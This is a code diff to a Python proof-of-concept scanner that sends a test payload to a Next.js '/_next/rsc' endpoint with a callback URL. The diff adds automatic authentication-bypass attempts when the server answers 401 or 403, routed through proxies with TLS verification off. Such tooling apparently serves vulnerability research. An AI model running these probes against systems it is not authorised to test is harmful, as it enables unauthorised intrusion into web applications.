@@ -31,7 +31,6 @@ import time
 import random
 import secrets
 import re
-import os
 from datetime import datetime
 import socket
 
@@ -550,7 +549,7 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'public_ip': public_ip,
             'local_ip': local_ip,
             'researcher': 'apskis',
-            'scanner_version': 'v2.17',
+            'scanner_version': 'v2.18',
             'user_agent': user_agent,
             'proxy_used': mask_credentials(proxy) if proxy else None,
             'request_headers': {k: v for k, v in headers.items() if k != 'User-Agent'}
@@ -652,6 +651,28 @@ Disable with --no-auth-bypass if needed.
 
     result = send_math_poc(args.url, args.endpoint, args.proxy, args.callback, args.timeout, args.ca_cert)
 
+    bypass_results = None
+
+    # Auto-run auth bypass tests on 401/403 if not disabled
+    if result and result.get('status') in [401, 403] and not args.no_auth_bypass:
+        # Setup proxy for bypass tests
+        proxies = None
+        if args.proxy:
+            proxies = {'http': args.proxy, 'https': args.proxy}
+        elif os.environ.get('PROXY'):
+            proxy = os.environ.get('PROXY')
+            proxies = {'http': proxy, 'https': proxy}
+        elif os.environ.get('HTTP_PROXY'):
+            proxy = os.environ.get('HTTP_PROXY')
+            proxies = {'http': proxy, 'https': os.environ.get('HTTPS_PROXY', proxy)}
+
+        verify = args.ca_cert if args.ca_cert else False
+        payload, _ = create_math_payload()
+        
+        bypass_results = run_auth_bypass_tests(
+            args.url, args.endpoint, payload, proxies, args.timeout, verify, args.callback
+        )
+
     if result:
         print(f"\n{'='*60}")
         print("INITIAL TEST RESULTS")
@@ -675,8 +696,11 @@ Disable with --no-auth-bypass if needed.
         elif 'error' in result:
             print(f"\n[✗] Test failed: {result.get('status')}")
         elif result.get('status') in [401, 403]:
-            print(f"\n[✗] Request rejected ({result.get('status')}) - NOT vulnerable via this endpoint")
-            print(f"    The response data is just echoed request info, not execution")
+            if not args.no_auth_bypass:
+                print(f"\n[✗] Request rejected ({result.get('status')}) - Auth bypass tests completed above")
+            else:
+                print(f"\n[✗] Request rejected ({result.get('status')}) - NOT vulnerable via this endpoint")
+                print(f"    The response data is just echoed request info, not execution")
         else:
             print(f"\n[*] No code execution detected")
             print(f"    This is expected - actual exploitation requires specific Flight protocol payloads")
